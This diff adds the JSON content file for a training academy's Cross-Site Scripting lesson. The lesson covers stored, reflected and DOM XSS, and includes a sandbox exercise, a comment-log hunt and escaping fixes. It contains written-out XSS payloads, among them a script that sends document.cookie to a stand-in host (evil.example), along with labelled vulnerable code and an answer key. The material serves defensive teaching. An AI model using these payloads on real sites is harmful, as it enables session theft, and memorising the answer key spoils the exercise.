@@ -1,0 +1,290 @@
+{
+  "_comment": "Lesson content for CyberGuard's Training Academy. Edit text here and restart the server. 'check' holds the secret answer and is never sent to the browser.",
+  "slug": "cross-site-scripting",
+  "title": "Cross-Site Scripting (XSS)",
+  "difficulty": "intermediate",
+  "est_minutes": 20,
+  "summary": "Make a blog run your JavaScript in every visitor's browser, trace the attacker in the comment log, then neutralise it.",
+  "objectives": [
+    "Explain stored, reflected and DOM-based XSS",
+    "Run a payload in a sandboxed page",
+    "Find XSS attempts in application logs",
+    "Fix it with output escaping and know the extra layers"
+  ],
+  "steps": [
+    {
+      "key": "story",
+      "stage": "story",
+      "title": "Pop-ups on the company blog",
+      "blocks": [
+        {
+          "type": "text",
+          "text": "Employees reading the IT team's blog post about passwords start seeing strange pop-ups. A few hours later, two of them have been logged out of the HR portal and someone has changed their bank details."
+        },
+        {
+          "type": "text",
+          "text": "A single blog comment was carrying JavaScript. Every visitor's browser ran it as if the blog itself had sent it."
+        }
+      ]
+    },
+    {
+      "key": "how",
+      "stage": "how",
+      "title": "When a page runs someone else's code",
+      "blocks": [
+        {
+          "type": "flow",
+          "nodes": [
+            {
+              "label": "Attacker",
+              "sub": "posts a comment",
+              "tone": "red"
+            },
+            {
+              "label": "Server",
+              "sub": "stores it as-is",
+              "tone": "amber"
+            },
+            {
+              "label": "Victim's browser",
+              "sub": "renders the page",
+              "tone": "cyan"
+            },
+            {
+              "label": "Script runs",
+              "sub": "as the website",
+              "tone": "red"
+            }
+          ]
+        },
+        {
+          "type": "text",
+          "text": "Browsers trust everything inside a page equally. If a website copies user input into its HTML without escaping it, the browser cannot tell the site's code from the attacker's."
+        },
+        {
+          "type": "cards",
+          "items": [
+            {
+              "icon": "database",
+              "title": "Stored XSS",
+              "text": "Saved on the server (comments, profiles) and served to every visitor. The most dangerous kind."
+            },
+            {
+              "icon": "link",
+              "title": "Reflected XSS",
+              "text": "Bounced back from a URL, e.g. a search page that prints ?q= without escaping. Needs the victim to click a link."
+            },
+            {
+              "icon": "code-xml",
+              "title": "DOM-based XSS",
+              "text": "Happens entirely in JavaScript, e.g. element.innerHTML = location.hash."
+            }
+          ]
+        }
+      ]
+    },
+    {
+      "key": "watch",
+      "stage": "watch",
+      "title": "Replay: a comment that steals sessions",
+      "check": {
+        "type": "replay_watched"
+      },
+      "blocks": [
+        {
+          "type": "text",
+          "text": "Watch a stored XSS attack steal a login cookie that is not protected by httpOnly."
+        }
+      ],
+      "panel": {
+        "type": "replay",
+        "title": "Stored XSS",
+        "frames": [
+          {
+            "caption": "The attacker posts a comment containing a script tag.",
+            "attacker": "Great post! <script>fetch('//evil.example/c?'+document.cookie)</script>",
+            "request": "",
+            "server": "",
+            "data": "",
+            "focus": "attacker",
+            "alert": false
+          },
+          {
+            "caption": "The blog saves the comment exactly as typed.",
+            "attacker": "",
+            "request": "POST /comments\nbody=Great post! <script>...",
+            "server": "INSERT INTO comments (body) VALUES (...)",
+            "data": "",
+            "focus": "server",
+            "alert": false
+          },
+          {
+            "caption": "An employee opens the post. The server pastes the comment into the HTML.",
+            "attacker": "",
+            "request": "",
+            "server": "<div class=\"comment\">Great post! <script>fetch(...)</script></div>",
+            "data": "",
+            "focus": "server",
+            "alert": true
+          },
+          {
+            "caption": "The employee's browser runs the script as if the blog wrote it.",
+            "attacker": "",
+            "request": "GET //evil.example/c?session=8f2c41a9...",
+            "server": "",
+            "data": "",
+            "focus": "request",
+            "alert": true
+          },
+          {
+            "caption": "The attacker now has the session cookie and can act as the employee.",
+            "attacker": "",
+            "request": "",
+            "server": "",
+            "data": "Session 8f2c41a9... captured",
+            "focus": "data",
+            "alert": true
+          }
+        ],
+        "labels": {
+          "attacker": "Attacker",
+          "request": "Network",
+          "server": "Blog server / page",
+          "data": "Result"
+        }
+      }
+    },
+    {
+      "key": "try",
+      "stage": "try",
+      "title": "Make the blog run your script",
+      "xp": 75,
+      "coins": 15,
+      "check": {
+        "type": "sandbox_result",
+        "goal": "script_executed"
+      },
+      "blocks": [
+        {
+          "type": "text",
+          "text": "Post a comment that runs JavaScript when the page loads. Try alert('XSS'). The preview is an isolated page: your script cannot reach CyberGuard or the internet."
+        },
+        {
+          "type": "callout",
+          "tone": "tip",
+          "title": "Hint",
+          "text": "A <script> tag works. So does an image that fails to load and has an onerror handler."
+        }
+      ],
+      "panel": {
+        "type": "sandbox",
+        "sandbox": "xss_comment",
+        "mode": "vulnerable",
+        "title": "Daily Byte blog: comments (vulnerable)"
+      }
+    },
+    {
+      "key": "detect",
+      "stage": "detect",
+      "title": "Trace the attacker in the comment log",
+      "check": {
+        "type": "ip_block",
+        "answer": "45.155.205.233",
+        "success_text": "Correct. 45.155.205.233 posted a script tag, an onerror handler, an svg onload and a javascript: link. Real visitors don't write HTML in comments.",
+        "failure_text": "That address writes normal comments. Search for <script, onerror, onload or javascript:."
+      },
+      "blocks": [
+        {
+          "type": "text",
+          "text": "This is the blog's application log of new comments. Find the address posting executable HTML and block it."
+        }
+      ],
+      "panel": {
+        "type": "log_hunt",
+        "file": "/var/log/dailybyte/comments.log",
+        "lines": [
+          "2026-11-19 14:05:05 comment.new post=five-password-tips ip=192.0.2.18 body=\"Can you cover password managers next?\"",
+          "2026-11-19 14:08:47 comment.new post=five-password-tips ip=198.51.100.61 body=\"Great tips, thanks!\"",
+          "2026-11-19 14:09:44 comment.new post=five-password-tips ip=172.16.8.4 body=\"Nice post <3\"",
+          "2026-11-19 14:10:52 comment.new post=five-password-tips ip=100.64.3.90 body=\"Shared this with my team.\"",
+          "2026-11-19 14:11:41 comment.new post=five-password-tips ip=45.155.205.233 body=\"<script>fetch('//evil.example/c?'+document.cookie)</script>\"",
+          "2026-11-19 14:16:20 comment.new post=five-password-tips ip=192.0.2.18 body=\"Can you cover password managers next?\"",
+          "2026-11-19 14:16:59 comment.new post=five-password-tips ip=198.51.100.61 body=\"Great tips, thanks!\"",
+          "2026-11-19 14:21:01 comment.new post=five-password-tips ip=203.0.113.40 body=\"Is a 4-word passphrase enough?\"",
+          "2026-11-19 14:21:56 comment.new post=five-password-tips ip=45.155.205.233 body=\"<img src=x onerror=alert(document.domain)>\"",
+          "2026-11-19 14:24:19 comment.new post=five-password-tips ip=198.51.100.61 body=\"Great tips, thanks!\"",
+          "2026-11-19 14:28:16 comment.new post=five-password-tips ip=198.51.100.61 body=\"Great tips, thanks!\"",
+          "2026-11-19 14:29:39 comment.new post=five-password-tips ip=45.155.205.233 body=\"<svg onload=alert(1)>\"",
+          "2026-11-19 14:31:53 comment.new post=five-password-tips ip=172.16.8.4 body=\"Nice post <3\"",
+          "2026-11-19 14:32:44 comment.new post=five-password-tips ip=172.16.8.4 body=\"Nice post <3\"",
+          "2026-11-19 14:36:27 comment.new post=five-password-tips ip=198.51.100.61 body=\"Great tips, thanks!\"",
+          "2026-11-19 14:38:40 comment.new post=five-password-tips ip=45.155.205.233 body=\"<a href=\"javascript:alert('xss')\">win a prize</a>\"",
+          "2026-11-19 14:39:23 comment.new post=five-password-tips ip=172.16.8.4 body=\"Nice post <3\"",
+          "2026-11-19 14:40:51 comment.new post=five-password-tips ip=100.64.3.90 body=\"Shared this with my team.\""
+        ]
+      }
+    },
+    {
+      "key": "defend",
+      "stage": "defend",
+      "title": "Escape the output",
+      "xp": 25,
+      "coins": 5,
+      "check": {
+        "type": "sandbox_result",
+        "goal": "payload_neutralised"
+      },
+      "blocks": [
+        {
+          "type": "text",
+          "text": "The main fix is **output encoding**: before putting user text into HTML, turn < > \" ' & into harmless codes like &lt;. The browser then shows the text instead of running it."
+        },
+        {
+          "type": "tabs",
+          "tabs": [
+            {
+              "label": "Vulnerable (Python)",
+              "lang": "python",
+              "code": "html = f'<div class=\"comment\">{comment}</div>'",
+              "tone": "bad"
+            },
+            {
+              "label": "Fixed (Python)",
+              "lang": "python",
+              "code": "from html import escape\nhtml = f'<div class=\"comment\">{escape(comment)}</div>'",
+              "tone": "good"
+            },
+            {
+              "label": "Vulnerable (JS)",
+              "lang": "javascript",
+              "code": "box.innerHTML = comment;",
+              "tone": "bad"
+            },
+            {
+              "label": "Fixed (JS)",
+              "lang": "javascript",
+              "code": "box.textContent = comment;",
+              "tone": "good"
+            }
+          ]
+        },
+        {
+          "type": "text",
+          "text": "The sandbox now escapes comments. Post the same payload and confirm it shows as plain text."
+        },
+        {
+          "type": "callout",
+          "tone": "tip",
+          "title": "Extra layers CyberGuard uses",
+          "text": "1) Jinja2 templates escape automatically. 2) js/core/dom.js only ever uses textContent. 3) A Content-Security-Policy blocks inline scripts. 4) The login cookie is httpOnly, so even a working XSS could not read it."
+        }
+      ],
+      "panel": {
+        "type": "sandbox",
+        "sandbox": "xss_comment",
+        "mode": "safe",
+        "title": "Daily Byte blog: comments (fixed)"
+      }
+    }
+  ]
+}
